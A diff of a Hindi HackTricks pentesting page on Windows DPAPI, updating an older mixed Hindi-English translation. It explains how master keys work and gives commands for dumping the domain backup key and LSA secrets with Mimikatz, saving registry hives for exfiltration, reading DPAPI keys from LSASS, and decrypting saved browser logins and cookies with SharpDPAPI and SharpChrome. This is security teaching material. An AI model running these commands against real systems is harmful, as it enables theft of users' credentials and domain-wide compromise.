@@ -1,38 +1,38 @@
-# DPAPI - Passwords निकालना
+# <span class="translation-source-anchor" id="dpapi---extracting-passwords"></span>DPAPI - पासवर्ड निकालना
 
 {{#include ../../banners/hacktricks-training.md}}
 
 
 
-## DPAPI क्या है
+## <span class="translation-source-anchor" id="what-is-dpapi"></span>DPAPI क्या है
 
-Data Protection API (DPAPI) का उपयोग मुख्य रूप से Windows operating system में **asymmetric private keys के symmetric encryption** के लिए किया जाता है। इसमें entropy के एक महत्वपूर्ण स्रोत के रूप में user या system secrets का उपयोग होता है। यह तरीका developers के लिए encryption को आसान बनाता है: वे user के logon secrets से बनी key का उपयोग करके data encrypt कर सकते हैं, या system encryption के लिए system के domain authentication secrets का उपयोग कर सकते हैं। इससे developers को encryption key की सुरक्षा खुद manage करने की ज़रूरत नहीं पड़ती।
+डेटा प्रोटेक्शन API (DPAPI) का उपयोग मुख्य रूप से Windows ऑपरेटिंग सिस्टम में **असममित निजी कुंजियों के सममित एन्क्रिप्शन** के लिए किया जाता है, जिसमें एन्ट्रॉपी के एक महत्वपूर्ण स्रोत के रूप में उपयोगकर्ता या सिस्टम के सीक्रेट का उपयोग होता है। यह तरीका डेवलपर के लिए एन्क्रिप्शन को सरल बनाता है, क्योंकि इससे वे उपयोगकर्ता के लॉगऑन सीक्रेट से प्राप्त कुंजी का उपयोग करके डेटा एन्क्रिप्ट कर सकते हैं या, सिस्टम एन्क्रिप्शन के लिए, सिस्टम के डोमेन प्रमाणीकरण सीक्रेट का उपयोग कर सकते हैं, जिससे डेवलपर को एन्क्रिप्शन कुंजी की सुरक्षा स्वयं प्रबंधित करने की आवश्यकता नहीं रहती।
 
-DPAPI का उपयोग करने का सबसे आम तरीका **`CryptProtectData` और `CryptUnprotectData`** functions के ज़रिए है। ये applications को वर्तमान में logged-on process के security context का उपयोग करके data encrypt और decrypt करने देते हैं। डिफ़ॉल्ट रूप से, data को केवल वही user या system context decrypt कर सकता है जिसने उसे encrypt किया था।<sup>[[2]](#references)[[3]](#references)</sup>
+DPAPI का उपयोग करने का सबसे आम तरीका **`CryptProtectData` और `CryptUnprotectData`** फ़ंक्शन के ज़रिए है, जो एप्लिकेशन को वर्तमान में लॉग-इन प्रक्रिया के सुरक्षा संदर्भ का उपयोग करके डेटा एन्क्रिप्ट और डिक्रिप्ट करने की अनुमति देते हैं। डिफ़ॉल्ट रूप से, डेटा को केवल वही उपयोगकर्ता या सिस्टम संदर्भ डिक्रिप्ट कर सकता है जिसने उसे एन्क्रिप्ट किया था।<sup>[[2]](#references)[[3]](#references)</sup>
 
-ये functions encryption और decryption के दौरान इस्तेमाल होने वाला एक वैकल्पिक **entropy parameter** भी स्वीकार करते हैं। वैकल्पिक entropy से protected data को decrypt करने के लिए उसी entropy value की आवश्यकता होती है।<sup>[[2]](#references)[[6]](#references)</sup>
+ये फ़ंक्शन एन्क्रिप्शन और डिक्रिप्शन के दौरान उपयोग किया जाने वाला वैकल्पिक **एन्ट्रॉपी पैरामीटर** भी स्वीकार करते हैं। वैकल्पिक एन्ट्रॉपी से सुरक्षित डेटा को डिक्रिप्ट करने के लिए उसी एन्ट्रॉपी मान की आवश्यकता होती है।<sup>[[2]](#references)[[6]](#references)</sup>
 
-### Users key generation
+### <span class="translation-source-anchor" id="users-key-generation"></span>उपयोगकर्ता की कुंजी जनरेशन
 
-DPAPI user के credentials से एक user-specific value (जिसे अक्सर **pre-key** कहा जाता है) बनाता है। इसे बनाने का सटीक तरीका account और operating-system version पर निर्भर करता है। उदाहरण के लिए, Impacket SHA-1 digest of the UTF-16LE password पर आधारित एक HMAC-SHA1 path, password के MD4/NT hash पर आधारित एक अन्य path, और Protected Users के लिए PBKDF2-SHA256-derived path आज़माता है। इसी वजह से offline tooling अक्सर plaintext password या उपलब्ध NT hash से आवश्यक material derive कर सकती है।<sup>[[2]](#references)[[10]](#references)</sup>
+DPAPI उपयोगकर्ता की क्रेडेंशियल से उपयोगकर्ता-विशिष्ट मान (जिसे अक्सर **प्री-की** कहा जाता है) प्राप्त करता है। इसकी सटीक व्युत्पत्ति खाते और ऑपरेटिंग सिस्टम के संस्करण पर निर्भर करती है। उदाहरण के लिए, Impacket UTF-16LE पासवर्ड के SHA-1 डाइजेस्ट पर आधारित HMAC-SHA1 पथ, पासवर्ड के MD4/NT हैश पर आधारित एक अन्य पथ, और Protected Users के लिए PBKDF2-SHA256 से प्राप्त पथ आज़माता है। इसीलिए ऑफ़लाइन टूल अक्सर सादे-पाठ पासवर्ड या उपलब्ध NT हैश, दोनों में से किसी से भी आवश्यक सामग्री प्राप्त कर सकते हैं।<sup>[[2]](#references)[[10]](#references)</sup>
 
-यह खास तौर पर महत्वपूर्ण है, क्योंकि अगर attacker user का password hash प्राप्त कर ले, तो वह:
+यह विशेष रूप से दिलचस्प है, क्योंकि यदि किसी हमलावर को उपयोगकर्ता का पासवर्ड हैश मिल जाए, तो वह:
 
-- **उस user की key से DPAPI द्वारा encrypt किया गया कोई भी data decrypt** कर सकता है, और इसके लिए किसी API से संपर्क करने की ज़रूरत नहीं होती
-- valid DPAPI key बनाने की कोशिश में offline **password crack** कर सकता है
+- किसी API से संपर्क किए बिना, उस उपयोगकर्ता की कुंजी से **DPAPI का उपयोग करके एन्क्रिप्ट किए गए किसी भी डेटा को डिक्रिप्ट कर सकता है**
+- मान्य DPAPI कुंजी बनाने के लिए ऑफ़लाइन **पासवर्ड क्रैक करने की कोशिश कर सकता है**
 
-DPAPI हर protected blob के लिए नया master key बनाने के बजाय, प्रत्येक user के लिए एक या अधिक **master keys** रखता है। हर master key का एक **GUID** (Globally Unique Identifier) होता है, और encrypted blob में दर्ज होता है कि उसे किस master key से protect किया गया है।<sup>[[2]](#references)</sup>
+DPAPI हर सुरक्षित ब्लॉब के लिए नई मास्टर कुंजी बनाने के बजाय प्रत्येक उपयोगकर्ता के लिए एक या अधिक **मास्टर कुंजियाँ** रखता है। हर मास्टर कुंजी का एक **GUID** (Globally Unique Identifier) होता है, और एन्क्रिप्ट किए गए ब्लॉब में दर्ज होता है कि उसे कौन-सी मास्टर कुंजी सुरक्षित करती है।<sup>[[2]](#references)</sup>
 
-Master keys **`%APPDATA%\Microsoft\Protect\<sid>\<guid>`** directory में stored होती हैं, जहाँ `{SID}` user का Security Identifier है। Master-key file में user के **pre-key** से protected material होता है और, domain users के मामले में, **domain backup key** से protected recovery material भी होता है।<sup>[[2]](#references)</sup>
+मास्टर कुंजियाँ **`%APPDATA%\Microsoft\Protect\<sid>\<guid>`** डायरेक्टरी में संग्रहीत होती हैं, जहाँ `{SID}` उपयोगकर्ता का सुरक्षा पहचानकर्ता है। मास्टर-कुंजी फ़ाइल में उपयोगकर्ता की **प्री-की** से सुरक्षित सामग्री होती है और, डोमेन उपयोगकर्ताओं के लिए, **डोमेन बैकअप कुंजी** से सुरक्षित रिकवरी सामग्री होती है।<sup>[[2]](#references)</sup>
 
-ध्यान दें कि **master key को encrypt करने के लिए इस्तेमाल होने वाली domain key domain controllers में होती है और कभी नहीं बदलती**। इसलिए, अगर attacker के पास domain controller का access है, तो वह domain backup key प्राप्त करके domain के सभी users की master keys decrypt कर सकता है।<sup>[[2]](#references)</sup>
+ध्यान दें कि **मास्टर कुंजी को एन्क्रिप्ट करने के लिए इस्तेमाल की जाने वाली डोमेन कुंजी डोमेन कंट्रोलरों में होती है और कभी नहीं बदलती**, इसलिए यदि किसी हमलावर को डोमेन कंट्रोलर तक पहुँच मिल जाए, तो वह डोमेन बैकअप कुंजी प्राप्त करके डोमेन के सभी उपयोगकर्ताओं की मास्टर कुंजियों को डिक्रिप्ट कर सकता है।<sup>[[2]](#references)</sup>
 
-Encrypted blobs के headers में उस **master key का GUID** होता है जिसका उपयोग उनके भीतर का data encrypt करने के लिए किया गया था।
+एन्क्रिप्ट किए गए ब्लॉब के हेडर में उस **मास्टर कुंजी का GUID** होता है जिसका उपयोग उसके भीतर का डेटा एन्क्रिप्ट करने के लिए किया गया था।
 
 > [!TIP]
-> DPAPI encrypted blobs की शुरुआत **`01 00 00 00`** से होती है
+> DPAPI एन्क्रिप्ट किए गए ब्लॉब की शुरुआत **`01 00 00 00`** से होती है
 
-Master keys खोजें:
+मास्टर कुंजियाँ खोजें:
 
 ```bash
 Get-ChildItem C:\Users\USER\AppData\Roaming\Microsoft\Protect\
@@ -43,26 +43,26 @@ Get-ChildItem -Hidden C:\Users\USER\AppData\Roaming\Microsoft\Protect\{SID}
 Get-ChildItem -Hidden C:\Users\USER\AppData\Local\Microsoft\Protect\{SID}
 ```
 
-This एक user की कई Master Keys कुछ इस तरह दिखेंगी:
+किसी उपयोगकर्ता की कई मास्टर कुंजियाँ इस तरह दिखती हैं:
 
-![What is DPAPI - Users key generation: इस तरह एक user की कई Master Keys दिखेंगी](<../../images/image (1121).png>)
+![DPAPI क्या है - उपयोगकर्ता कुंजी जनरेशन: उपयोगकर्ता की कई मास्टर कुंजियाँ कुछ इस तरह दिखेंगी](<../../images/image (1121).png>)
 
-### Machine/System key generation
+### <span class="translation-source-anchor" id="machinesystem-key-generation"></span>मशीन/सिस्टम कुंजी जनरेशन
 
-यह वह key है जिसका उपयोग machine data encrypt करने के लिए करती है। यह **DPAPI_SYSTEM LSA secret** पर आधारित है, जो एक विशेष key है जिसे केवल SYSTEM user ही access कर सकता है। इस key का उपयोग ऐसे data को encrypt करने के लिए किया जाता है जिसे system को खुद access करना ज़रूरी होता है, जैसे machine-level credentials या system-wide secrets।<sup>[[2]](#references)</sup>
+यह वह कुंजी है जिसका उपयोग मशीन डेटा एन्क्रिप्ट करने के लिए करती है। यह **DPAPI_SYSTEM LSA secret** पर आधारित है, जो एक विशेष कुंजी है जिसे केवल SYSTEM उपयोगकर्ता ही एक्सेस कर सकता है। इस कुंजी का उपयोग ऐसे डेटा को एन्क्रिप्ट करने के लिए किया जाता है जिसे सिस्टम को स्वयं एक्सेस करना हो, जैसे मशीन-स्तर के क्रेडेंशियल या सिस्टम-व्यापी सीक्रेट।<sup>[[2]](#references)</sup>
 
-ध्यान दें कि इन keys का **domain backup नहीं होता**, इसलिए इन्हें केवल locally access किया जा सकता है:
+ध्यान दें कि इन कुंजियों का **डोमेन बैकअप नहीं होता** , इसलिए इन्हें केवल स्थानीय रूप से एक्सेस किया जा सकता है:
 
-- **Mimikatz** `mimikatz lsadump::secrets` command का उपयोग करके LSA secrets dump कर इसे access कर सकता है
-- यह secret registry में stored होता है, इसलिए कोई administrator इसे access करने के लिए **DACL permissions modify कर सकता है**। Registry path है: `HKEY_LOCAL_MACHINE\SECURITY\Policy\Secrets\DPAPI_SYSTEM`
-- Registry hives से offline extraction भी संभव है। उदाहरण के लिए, target पर administrator के रूप में hives save करें और उन्हें exfiltrate करें:
+- **Mimikatz** कमांड का उपयोग करके LSA secrets डंप कर इसे एक्सेस कर सकता है: `mimikatz lsadump::secrets`
+- सीक्रेट रजिस्ट्री में संग्रहीत होता है, इसलिए कोई एडमिनिस्ट्रेटर इसे एक्सेस करने के लिए DACL अनुमतियों को **संशोधित कर सकता है**। रजिस्ट्री पथ है: `HKEY_LOCAL_MACHINE\SECURITY\Policy\Secrets\DPAPI_SYSTEM`
+- रजिस्ट्री हाइव से ऑफ़लाइन निष्कर्षण भी संभव है। उदाहरण के लिए, लक्ष्य मशीन पर एडमिनिस्ट्रेटर के रूप में हाइव सहेजें और उन्हें बाहर भेजें:
 
 ```cmd
 reg save HKLM\SYSTEM C:\Windows\Temp\system.hiv
 reg save HKLM\SECURITY C:\Windows\Temp\security.hiv
 ```
 
-फिर अपने analysis box पर, hives से DPAPI_SYSTEM LSA secret निकालें और machine-scope DPAPI blobs को decrypt करने के लिए उसका उपयोग करें (उदाहरण के लिए, machine-protected application credentials या Wi-Fi profiles):
+फिर अपने विश्लेषण सिस्टम पर, हाइव से DPAPI_SYSTEM LSA secret पुनर्प्राप्त करें और मशीन-स्कोप DPAPI ब्लॉब को डिक्रिप्ट करने के लिए इसका उपयोग करें (उदाहरण के लिए, मशीन-संरक्षित एप्लिकेशन क्रेडेंशियल या Wi-Fi प्रोफ़ाइल):
 
 ```text
 mimikatz lsadump::secrets /system:C:\path\system.hiv /security:C:\path\security.hiv
@@ -75,28 +75,28 @@ Veeam-विशिष्ट DPAPI उदाहरण:
 ../../network-services-pentesting/pentesting-veeam-backup-and-replication.md
 {{#endref}}
 
-### DPAPI द्वारा सुरक्षित डेटा
+### <span class="translation-source-anchor" id="protected-data-by-dpapi"></span>DPAPI द्वारा संरक्षित डेटा
 
-DPAPI द्वारा सुरक्षित व्यक्तिगत डेटा में शामिल हैं:
+DPAPI द्वारा संरक्षित व्यक्तिगत डेटा में शामिल हैं:
 
-- Windows creds
-- Internet Explorer और Google Chrome के passwords और auto-completion डेटा
-- Outlook और Windows Mail जैसे applications के E-mail और internal FTP account passwords
-- Shared folders, resources, wireless networks और Windows Vault के passwords, जिनमें encryption keys भी शामिल हैं
-- Remote desktop connections, .NET Passport और विभिन्न encryption तथा authentication उद्देश्यों के लिए private keys के passwords
-- Credential Manager द्वारा प्रबंधित network passwords और CryptProtectData का उपयोग करने वाले applications, जैसे Skype, MSN messenger और अन्य में व्यक्तिगत डेटा
-- Registry के अंदर encrypted blobs
+- Windows क्रेडेंशियल
+- Internet Explorer और Google Chrome के पासवर्ड और ऑटो-कम्प्लीशन डेटा
+- Outlook और Windows Mail जैसे एप्लिकेशन के ई-मेल और आंतरिक FTP खाते के पासवर्ड
+- साझा फ़ोल्डर, संसाधन, वायरलेस नेटवर्क और Windows Vault के पासवर्ड, जिनमें एन्क्रिप्शन कुंजियाँ भी शामिल हैं
+- रिमोट डेस्कटॉप कनेक्शन, .NET Passport के पासवर्ड और विभिन्न एन्क्रिप्शन तथा प्रमाणीकरण उद्देश्यों के लिए निजी कुंजियाँ
+- Credential Manager द्वारा प्रबंधित नेटवर्क पासवर्ड और CryptProtectData का उपयोग करने वाले एप्लिकेशन में व्यक्तिगत डेटा, जैसे Skype, MSN messenger आदि
+- रजिस्ट्री के अंदर एन्क्रिप्टेड ब्लॉब
 - ...
 
-System द्वारा सुरक्षित डेटा में शामिल हैं:
-- Wifi passwords
+सिस्टम द्वारा संरक्षित डेटा में शामिल हैं:
+- Wi-Fi पासवर्ड
 - ...
 
-Scheduled-task passwords, LSA-secret से जुड़ा एक अलग मामला हैं। [Password logon type](https://learn.microsoft.com/en-us/windows/win32/api/taskschd/ne-taskschd-task_logon_type) के साथ registered कोई task, local administrator/SYSTEM recovery के लिए password store कर सकता है; S4U या interactive-token task से यह साबित नहीं होता कि password save किया गया था। Task का principal और logon type, केवल उसके run-as name की तुलना में अधिक भरोसेमंद संकेत हैं।
+शेड्यूल किए गए टास्क के पासवर्ड, LSA secret से जुड़ा एक अलग प्रश्न है। [Password logon type](https://learn.microsoft.com/en-us/windows/win32/api/taskschd/ne-taskschd-task_logon_type) के साथ पंजीकृत टास्क स्थानीय एडमिनिस्ट्रेटर/SYSTEM रिकवरी के लिए पासवर्ड संग्रहीत कर सकता है; S4U या इंटरैक्टिव-टोकन टास्क से यह साबित नहीं होता कि कोई पासवर्ड सहेजा गया था। टास्क का principal और logon type, केवल उसके run-as नाम की तुलना में अधिक विश्वसनीय संकेतक हैं।
 
-### Master key निकालने के विकल्प
+### <span class="translation-source-anchor" id="master-key-extraction-options"></span>मास्टर कुंजियाँ निकालने के विकल्प
 
-- यदि user के पास domain admin privileges हैं, तो वह domain में सभी user master keys को decrypt करने के लिए **domain backup key** तक पहुँच सकता है:
+- यदि उपयोगकर्ता के पास डोमेन एडमिन के विशेषाधिकार हैं, तो वह डोमेन की सभी उपयोगकर्ता मास्टर कुंजियों को डिक्रिप्ट करने के लिए **डोमेन बैकअप कुंजी** तक पहुँच सकता है:
 
 ```bash
 # Mimikatz
@@ -106,21 +106,21 @@ lsadump::backupkeys /system:<DOMAIN CONTROLLER> /export
 SharpDPAPI.exe backupkey [/server:SERVER.domain] [/file:key.pvk]
 ```
 
-- लोकल admin privileges के साथ, सभी connected users की DPAPI master keys और SYSTEM key निकालने के लिए **LSASS memory तक पहुंचना** संभव है।
+- लोकल एडमिन के विशेषाधिकारों के साथ, सभी लॉग-इन उपयोगकर्ताओं की DPAPI मास्टर कुंजियाँ और SYSTEM कुंजी निकालने के लिए **LSASS मेमोरी तक पहुँचना** संभव है।
 
 ```bash
 # Mimikatz
 mimikatz sekurlsa::dpapi
 ```
 
-- यदि user के पास local admin privileges हैं, तो वे machine master keys को decrypt करने के लिए **DPAPI_SYSTEM LSA secret** तक access कर सकते हैं:
+- यदि उपयोगकर्ता के पास लोकल एडमिन के विशेषाधिकार हैं, तो वह मशीन की मास्टर कुंजियों को डिक्रिप्ट करने के लिए **DPAPI_SYSTEM LSA सीक्रेट** तक पहुँच सकता है:
 
 ```bash
 # Mimikatz
 lsadump::secrets /system:DPAPI_SYSTEM /export
 ```
 
-- यदि user का password या NTLM hash ज्ञात है, तो आप **user की master keys को सीधे decrypt कर सकते हैं**:
+- यदि उपयोगकर्ता का पासवर्ड या NTLM हैश ज्ञात है, तो आप **उपयोगकर्ता की मास्टर कुंजियों को सीधे डिक्रिप्ट** कर सकते हैं:
 
 ```bash
 # Mimikatz
@@ -130,7 +130,7 @@ dpapi::masterkey /in:<C:\PATH\MASTERKEY_LOCATON> /sid:<USER_SID> /password:<USER
 SharpDPAPI.exe masterkeys /password:PASSWORD
 ```
 
-- यदि आप user के रूप में किसी session में हैं, तो **RPC का उपयोग करके master keys decrypt करने के लिए backup key** के लिए DC से अनुरोध कर सकते हैं। यदि आप local admin हैं और user logged in है, तो आप उसका **session token चुरा सकते हैं**:
+- यदि आप उपयोगकर्ता के रूप में किसी सेशन में हैं, तो RPC का उपयोग करके मास्टर कुंजियों को डिक्रिप्ट करने के लिए DC से **बैकअप कुंजी माँगना** संभव है। यदि आप लोकल एडमिन हैं और उपयोगकर्ता लॉग इन है, तो इसके लिए आप **उसका सेशन टोकन चुरा** सकते हैं:
 
 ```bash
 # Mimikatz
@@ -141,7 +141,7 @@ SharpDPAPI.exe masterkeys /rpc
 ```
 
 
-## Vault की सूची
+## <span class="translation-source-anchor" id="list-vault"></span>Vault की सूची बनाएँ
 
 ```bash
 # From cmd
@@ -151,18 +151,18 @@ vaultcmd /listcreds:"Windows Credentials" /all
 mimikatz vault::list
 ```
 
-## DPAPI एन्क्रिप्ट किए गए डेटा तक पहुँचें
+## <span class="translation-source-anchor" id="access-dpapi-encrypted-data"></span>DPAPI-एन्क्रिप्टेड डेटा तक पहुँचें
 
-### DPAPI एन्क्रिप्ट किया गया डेटा खोजें
+### <span class="translation-source-anchor" id="find-dpapi-encrypted-data"></span>DPAPI-एन्क्रिप्टेड डेटा खोजें
 
 सामान्य उपयोगकर्ताओं की **सुरक्षित फ़ाइलें** यहाँ होती हैं:
 
 - `C:\Users\username\AppData\Roaming\Microsoft\Protect\*`
 - `C:\Users\username\AppData\Roaming\Microsoft\Credentials\*`
 - `C:\Users\username\AppData\Roaming\Microsoft\Vault\*`
-- ऊपर दिए गए paths में `\Roaming\` को `\Local\` से बदलकर भी देखें।
+- ऊपर दिए गए पथों में `\Roaming\` को `\Local\` से बदलकर भी देखें।
 
-Enumeration के उदाहरण:
+गणना के उदाहरण:
 
 ```bash
 dir /a:h C:\Users\username\AppData\Local\Microsoft\Credentials\
@@ -171,7 +171,7 @@ Get-ChildItem -Hidden C:\Users\username\AppData\Local\Microsoft\Credentials\
 Get-ChildItem -Hidden C:\Users\username\AppData\Roaming\Microsoft\Credentials\
 ```
 
-[**SharpDPAPI**](https://github.com/GhostPack/SharpDPAPI) file system, registry और B64 blobs में DPAPI encrypted blobs खोज सकता है:<sup>[[12]](#references)</sup>
+फ़ाइल सिस्टम, रजिस्ट्री और B64 ब्लॉब में DPAPI-एन्क्रिप्टेड ब्लॉब खोजने के लिए [**SharpDPAPI**](https://github.com/GhostPack/SharpDPAPI) का उपयोग किया जा सकता है:<sup>[[12]](#references)</sup>
 
 ```bash
 # Search blobs in the registry
@@ -188,18 +188,18 @@ search /type:file /path:C:\path\to\file
 search /type:base64 [/base:<base64 string>]
 ```
 
-ध्यान दें कि [**SharpChrome**](https://github.com/GhostPack/SharpDPAPI) (उसी repo से) का इस्तेमाल cookies जैसे संवेदनशील data को DPAPI का उपयोग करके decrypt करने के लिए किया जा सकता है।<sup>[[12]](#references)</sup>
+ध्यान दें कि उसी रिपॉज़िटरी का [**SharpChrome**](https://github.com/GhostPack/SharpDPAPI) कुकी जैसे संवेदनशील डेटा को DPAPI का उपयोग करके डिक्रिप्ट कर सकता है।<sup>[[12]](#references)</sup>
 
-#### Chromium/Edge/Electron की त्वरित recipes (SharpChrome)
+#### <span class="translation-source-anchor" id="chromiumedgeelectron-quick-recipes-sharpchrome"></span>Chromium/Edge/Electron के लिए त्वरित रेसिपी (SharpChrome)
 
-- मौजूदा user के लिए, saved logins/cookies का interactive decryption (Chrome 127+ के app-bound cookies के साथ भी काम करता है, क्योंकि user context में चलने पर extra key को user के Credential Manager से resolve किया जाता है):
+- वर्तमान उपयोगकर्ता के लिए, सेव किए गए लॉगिन/कुकीज़ का इंटरैक्टिव डिक्रिप्शन (Chrome 127+ की ऐप-बाउंड कुकीज़ के साथ भी काम करता है, क्योंकि उपयोगकर्ता कॉन्टेक्स्ट में चलने पर अतिरिक्त कुंजी उपयोगकर्ता के Credential Manager से प्राप्त होती है):
 
 ```cmd
 SharpChrome logins  /browser:edge  /unprotect
 SharpChrome cookies /browser:chrome /format:csv /unprotect
 ```
 
-- ऑफ़लाइन विश्लेषण, जब आपके पास केवल फ़ाइलें हों। पहले प्रोफ़ाइल के "Local State" से AES state key निकालें, फिर cookie DB को decrypt करने के लिए उसका उपयोग करें:
+- केवल फ़ाइलें उपलब्ध होने पर ऑफ़लाइन विश्लेषण। पहले प्रोफ़ाइल के "Local State" से AES स्टेट कुंजी निकालें, फिर कुकी DB को डिक्रिप्ट करने के लिए उसका उपयोग करें:
 
 ```cmd
 # Dump the AES state key from Local State (DPAPI will be used if running as the user)
@@ -208,14 +208,14 @@ SharpChrome statekeys /target:"C:\Users\bob\AppData\Local\Google\Chrome\User Dat
 SharpChrome cookies /target:"C:\Users\bob\AppData\Local\Google\Chrome\User Data\Default\Cookies" /statekey:48F5...AB /format:json
 ```
 
-- जब आपके पास DPAPI domain backup key (PVK) हो और target host पर admin access हो, तब पूरे domain में/दूरस्थ रूप से triage करें:
+- डोमेन-व्यापी/रिमोट ट्रायेज, जब आपके पास DPAPI डोमेन बैकअप कुंजी (PVK) हो और लक्ष्य होस्ट पर एडमिन अधिकार हों:
 
 ```cmd
 SharpChrome cookies /server:HOST01 /browser:edge /pvk:BASE64
 SharpChrome logins  /server:HOST01 /browser:chrome /pvk:key.pvk
 ```
 
-- यदि आपके पास user की DPAPI prekey/credkey (LSASS से) है, तो आप password cracking को छोड़कर सीधे profile data decrypt कर सकते हैं:
+- यदि आपके पास उपयोगकर्ता की DPAPI प्रीकी/क्रेडकी (LSASS से प्राप्त) है, तो आप पासवर्ड क्रैक करना छोड़कर सीधे प्रोफ़ाइल डेटा डिक्रिप्ट कर सकते हैं:
 
 ```cmd
 # For SharpChrome use /prekey; for SharpDPAPI use /credkey
@@ -223,12 +223,12 @@ SharpChrome cookies /browser:edge /prekey:SHA1_HEX
 SharpDPAPI.exe credentials /credkey:SHA1_HEX
 ```
 
-नोट्स
-- Chrome/Edge के नए builds कुछ cookies को "App-Bound" encryption का उपयोग करके store कर सकते हैं। अतिरिक्त app-bound key के बिना उन specific cookies को offline decrypt करना संभव नहीं है; इसे अपने-आप retrieve करने के लिए SharpChrome को target user context में चलाएँ। नीचे दिए गए Chrome security blog post को देखें।<sup>[[5]](#references)</sup>
+टिप्पणियाँ
+- Chrome/Edge के नए बिल्ड कुछ कुकीज़ को "App-Bound" एन्क्रिप्शन का उपयोग करके संग्रहीत कर सकते हैं। उस अतिरिक्त ऐप-बाउंड कुंजी के बिना उन विशिष्ट कुकीज़ को ऑफ़लाइन डिक्रिप्ट करना संभव नहीं है; इसे स्वचालित रूप से प्राप्त करने के लिए लक्ष्य उपयोगकर्ता के कॉन्टेक्स्ट में SharpChrome चलाएँ। नीचे दिए गए Chrome सुरक्षा ब्लॉग पोस्ट को देखें।<sup>[[5]](#references)</sup>
 
-### Access keys और data
+### <span class="translation-source-anchor" id="access-keys-and-data"></span>कुंजियों और डेटा तक पहुँचें
 
-- मौजूदा session से DPAPI encrypted files में से credentials पाने के लिए **SharpDPAPI** का उपयोग करें:
+- वर्तमान सत्र से DPAPI-एन्क्रिप्ट की गई फ़ाइलों से क्रेडेंशियल प्राप्त करने के लिए **SharpDPAPI का उपयोग करें** :
 
 ```bash
 # Decrypt user data
@@ -239,7 +239,7 @@ SharpDPAPI.exe [credentials|vaults|rdg|keepass|certificates|triage] /unprotect
 SharpDPAPI.exe machinetriage 
 ```
 
-- **credentials की जानकारी प्राप्त करें** जैसे encrypted data और guidMasterKey.<sup>[[3]](#references)</sup>
+- **क्रेडेंशियल की जानकारी प्राप्त करें** , जैसे एन्क्रिप्ट किया गया डेटा और guidMasterKey।<sup>[[3]](#references)</sup>
 
 ```bash
 mimikatz dpapi::cred /in:C:\Users\<username>\AppData\Local\Microsoft\Credentials\28350839752B38B238E5D56FDD7891A7
@@ -251,9 +251,9 @@ pbData             : b8f619[...snip...]b493fe
 [..]
 ```
 
-- **masterkeys तक पहुंचें**:
+- **मास्टरकी तक पहुँचें**:
 
-RPC का उपयोग करके **domain backup key** का अनुरोध करने वाले user की masterkey decrypt करें:
+RPC का उपयोग करके **डोमेन बैकअप की** माँग करने वाले उपयोगकर्ता की मास्टरकी डिक्रिप्ट करें:
 ```bash
 # Mimikatz
 dpapi::masterkey /in:"C:\Users\USER\AppData\Roaming\Microsoft\Protect\SID\GUID" /rpc
@@ -262,7 +262,7 @@ dpapi::masterkey /in:"C:\Users\USER\AppData\Roaming\Microsoft\Protect\SID\GUID" 
 SharpDPAPI.exe masterkeys /rpc
 ```
 
-**SharpDPAPI** tool masterkey decryption के लिए इन arguments को भी support करता है (ध्यान दें कि domains backup key पाने के लिए `/rpc`, plaintext password इस्तेमाल करने के लिए `/password`, या DPAPI domain private key file निर्दिष्ट करने के लिए `/pvk` का उपयोग किया जा सकता है...):<sup>[[12]](#references)</sup>
+**SharpDPAPI** टूल मास्टरकी डिक्रिप्शन के लिए ये आर्ग्युमेंट भी सपोर्ट करता है (ध्यान दें कि डोमेन की बैकअप की पाने के लिए `/rpc`, प्लेनटेक्स्ट पासवर्ड का उपयोग करने के लिए `/password`, या DPAPI डोमेन प्राइवेट-की फ़ाइल निर्दिष्ट करने के लिए `/pvk` का उपयोग किया जा सकता है...):<sup>[[12]](#references)</sup>
 
 ```
 /target:FILE/folder     -   triage a specific masterkey, or a folder full of masterkeys (otherwise triage local masterkeys)
@@ -276,7 +276,7 @@ SharpDPAPI.exe masterkeys /rpc
 /hashes                 -   output usermasterkey file 'hashes' in JTR/Hashcat format (no decryption)
 ```
 
-- **masterkey का उपयोग करके data को decrypt करें**:
+- **मास्टरकी का उपयोग करके डेटा डिक्रिप्ट करें**:
 
 ```bash
 # Mimikatz
@@ -286,7 +286,7 @@ dpapi::cred /in:C:\path\to\encrypted\file /masterkey:<MASTERKEY>
 SharpDPAPI.exe /target:<FILE/folder> /ntlm:<NTLM_HASH>
 ```
 
-**SharpDPAPI** टूल `credentials|vaults|rdg|keepass|triage|blob|ps` decryption के लिए इन arguments को भी support करता है (ध्यान दें कि domains backup key पाने के लिए `/rpc`, plaintext password इस्तेमाल करने के लिए `/password`, DPAPI domain private key file निर्दिष्ट करने के लिए `/pvk`, और current users session इस्तेमाल करने के लिए `/unprotect` का उपयोग किया जा सकता है...):<sup>[[12]](#references)</sup>
+**SharpDPAPI** टूल `credentials|vaults|rdg|keepass|triage|blob|ps` डिक्रिप्शन के लिए ये आर्ग्युमेंट भी सपोर्ट करता है (ध्यान दें कि डोमेन की बैकअप की पाने के लिए `/rpc`, प्लेनटेक्स्ट पासवर्ड का उपयोग करने के लिए `/password` का उपयोग किया जा सकता है, DPAPI डोमेन प्राइवेट-की फ़ाइल निर्दिष्ट करने के लिए `/pvk`, मौजूदा उपयोगकर्ता के सत्र का उपयोग करने के लिए `/unprotect`...):<sup>[[12]](#references)</sup>
 
 ```
 Decryption:
@@ -307,9 +307,9 @@ Targeting:
                         Note: not applicable to 'blob' or 'ps' commands
 ```
 
-- DPAPI prekey/credkey का सीधे उपयोग करना (password की आवश्यकता नहीं)
+- DPAPI prekey/credkey का सीधे उपयोग करना (पासवर्ड की आवश्यकता नहीं)
 
-यदि आप LSASS dump कर सकते हैं, तो Mimikatz अक्सर प्रति-logon DPAPI key दिखाता है, जिसका उपयोग plaintext password जाने बिना user की masterkeys को decrypt करने के लिए किया जा सकता है। इस value को सीधे tooling में दें:
+यदि आप LSASS का डंप ले सकते हैं, तो Mimikatz अक्सर प्रति-लॉगऑन DPAPI कुंजी दिखाता है, जिसका उपयोग प्लेनटेक्स्ट पासवर्ड जाने बिना उपयोगकर्ता की मास्टरकी डिक्रिप्ट करने के लिए किया जा सकता है। यह मान सीधे टूल को दें:
 
 ```cmd
 # SharpDPAPI accepts the "credkey" (domain or local SHA1)
@@ -320,7 +320,7 @@ SharpChrome logins /browser:edge /prekey:SHA1_HEX
 ```
 
 
-- **current user session** का उपयोग करके कुछ data decrypt करें:
+- **मौजूदा उपयोगकर्ता सत्र** का उपयोग करके कुछ डेटा डिक्रिप्ट करें:
 
 ```bash
 # Mimikatz
@@ -332,15 +332,15 @@ SharpDPAPI.exe blob /target:C:\path\to\encrypted\file /unprotect
 
 ---
 
-### Impacket dpapi.py से offline decryption
